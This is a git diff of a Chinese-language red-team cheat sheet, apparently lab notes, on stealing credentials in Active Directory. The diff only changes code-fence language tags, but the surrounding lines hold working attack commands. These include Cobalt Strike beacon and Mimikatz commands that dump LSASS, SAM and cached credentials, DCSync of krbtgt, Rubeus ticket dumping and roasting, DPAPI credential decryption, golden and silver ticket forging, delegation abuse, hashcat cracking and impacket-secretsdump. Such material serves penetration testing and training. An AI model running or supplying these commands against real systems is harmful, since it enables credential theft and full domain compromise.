@@ -35,7 +35,7 @@ beacon> mimikatz !sekurlsa::logonpasswords
 
 ### Mimikatz — sekurlsa::ekeys
 
-```
+```text
 beacon> mimikatz !sekurlsa::ekeys
 ```
 
@@ -50,7 +50,7 @@ beacon> mimikatz !sekurlsa::ekeys
 
 ### Mimikatz — lsadump::sam
 
-```
+```text
 beacon> mimikatz !lsadump::sam
 # 或使用链式调用
 beacon> mimikatz token::elevate ; lsadump::sam
@@ -68,7 +68,7 @@ beacon> mimikatz token::elevate ; lsadump::sam
 
 ### Mimikatz — lsadump::cache
 
-```
+```text
 beacon> mimikatz !lsadump::cache
 ```
 
@@ -86,7 +86,7 @@ beacon> mimikatz !lsadump::cache
 
 ### Rubeus klist
 
-```
+```text
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe klist
 ```
 
@@ -98,7 +98,7 @@ beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe klist
 
 ### Rubeus dump
 
-```
+```text
 # 提取特定用户的 TGT
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe dump /luid:0x7049f /service:krbtgt /nowrap
 ```
@@ -112,7 +112,7 @@ beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe dump /lui
 
 ## DCSync
 
-```
+```text
 # Cobalt Strike 内置 dcsync 命令
 beacon> dcsync DEV\krbtgt
 
@@ -168,7 +168,7 @@ beacon> mimikatz @lsadump::dcsync /user:DEV\krbtgt
 
 ### 常用命令
 
-```
+```text
 # NTLM 字典攻击
 hashcat -m 1000 -a 0 ntlm.txt rockyou.txt
 
@@ -201,7 +201,7 @@ hashcat -m 2100 dcc.txt wordlist
 
 ### 掩码文件示例 (.hcmask)
 
-```
+```text
 ?u?l?l?l?l?l?l?l?d
 ?u?l?l?l?l?l?l?l?l?d
 ?u?l?l?l?l?l?l?d
@@ -235,7 +235,7 @@ hashcat -m 2100 dcc.txt wordlist
 
 ### 凭据管理器
 
-```
+```text
 # 枚举保管库 (Vaults)
 beacon> run vaultcmd /list
 
@@ -252,7 +252,7 @@ beacon> execute-assembly C:\Tools\Seatbelt\Seatbelt.exe WindowsVault
 
 ### DPAPI 解密流程
 
-```
+```text
 凭据 blob (加密)
     ↓ 需要解密
 主密钥 (Master Key) → 存储在 Protect 目录
@@ -266,34 +266,34 @@ beacon> execute-assembly C:\Tools\Seatbelt\Seatbelt.exe WindowsVault
 
 **步骤 1: 找到凭据 blob**
 
-```
+```text
 beacon> ls C:\Users\bfarmer\AppData\Local\Microsoft\Credentials
 # 输出: DFBE70A7E5CC19A398EBF1B96859CE5D
 ```
 
 **步骤 2: 获取主密钥 GUID**
 
-```
+```text
 beacon> mimikatz dpapi::cred /in:C:\Users\bfarmer\AppData\Local\Microsoft\Credentials\DFBE70A7...
 # guidMasterKey : {bfc5090d-22fe-4058-...}
 ```
 
 **步骤 3a: 从 LSASS 缓存获取主密钥** (需要 SYSTEM)
 
-```
+```text
 beacon> mimikatz !sekurlsa::dpapi
 # 查找匹配 GUID 的 MasterKey
 ```
 
 **步骤 3b: 通过 RPC 获取主密钥** (需要用户上下文)
 
-```
+```text
 beacon> mimikatz dpapi::masterkey /in:C:\Users\bfarmer\AppData\Roaming\Microsoft\Protect\<SID>\<GUID> /rpc
 ```
 
 **步骤 4: 解密凭据**
 
-```
+```text
 beacon> mimikatz dpapi::cred /in:C:\Users\bfarmer\AppData\Local\Microsoft\Credentials\DFBE70A7... /masterkey:<key>
 # 输出: TargetName, UserName, Credential (明文)
 ```
@@ -314,7 +314,7 @@ beacon> mimikatz dpapi::cred /in:C:\Users\bfarmer\AppData\Local\Microsoft\Creden
 
 ### Kerberoasting
 
-```
+```sql
 # 枚举所有具有 SPN 的用户
 beacon> powershell Get-DomainUser -LDAPFilter "(servicePrincipalName=*)" | select serviceprincipalname, samaccountname
 
@@ -333,7 +333,7 @@ john --format=krb5tgs --wordlist=wordlist hash.txt
 
 ### ASREP Roasting
 
-```
+```text
 # 查找未启用 Kerberos 预认证的用户
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe asreproast /nowrap
 
@@ -363,7 +363,7 @@ hashcat -m 18200 hash.txt wordlist
 - 伪造任意用户的 TGT
 - 需要: Domain SID, Domain Name, krbtgt NTLM hash
 
-```
+```text
 mimikatz # kerberos::golden /user:Administrator /domain:dev.cyberbotic.io /sid:S-1-5-21-... /krbtgt:<ntlm> /id:500
 ```
 
@@ -374,13 +374,13 @@ mimikatz # kerberos::golden /user:Administrator /domain:dev.cyberbotic.io /sid:S
 - 不需要 DC 交互
 - 需要: Domain SID, Domain Name, Target Service, Service Account NTLM hash
 
-```
+```text
 mimikatz # kerberos::golden /user:Administrator /domain:dev.cyberbotic.io /sid:S-1-5-21-... /target:sql-2.dev.cyberbotic.io /service:MSSQLSvc /rc4:<ntlm> /id:500
 ```
 
 ### DCSync
 
-```
+```bash
 # Cobalt Strike
 beacon> dcsync DEV\krbtgt
 
@@ -399,7 +399,7 @@ mimikatz # lsadump::dcsync /user:DEV\krbtgt
 
 ## 无约束委派 (Unconstrained Delegation)
 
-```
+```text
 # 查找配置无约束委派的计算机
 beacon> powershell Get-DomainComputer -Unconstrained
 
@@ -419,7 +419,7 @@ beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe dump /lui
 
 ## 约束委派 (Constrained Delegation)
 
-```
+```text
 # 查找约束委派
 beacon> execute-assembly C:\Tools\ADSearch\ADSearch\bin\Release\ADSearch.exe --search "(&(objectCategory=computer)(msds-allowedtodelegateto=*))" --attributes dnshostname,samaccountname,msds-allowedtodelegateto --json
 
@@ -436,7 +436,7 @@ beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe s4u /impe
 
 ## Impacket 凭证工具速查
 
-```
+```bash
 # secretsdump (远程 SAM/LSA/NTDS 转储)
 impacket-secretsdump DOMAIN/user:pass@target
 impacket-secretsdump -hashes :<ntlm> DOMAIN/user@target
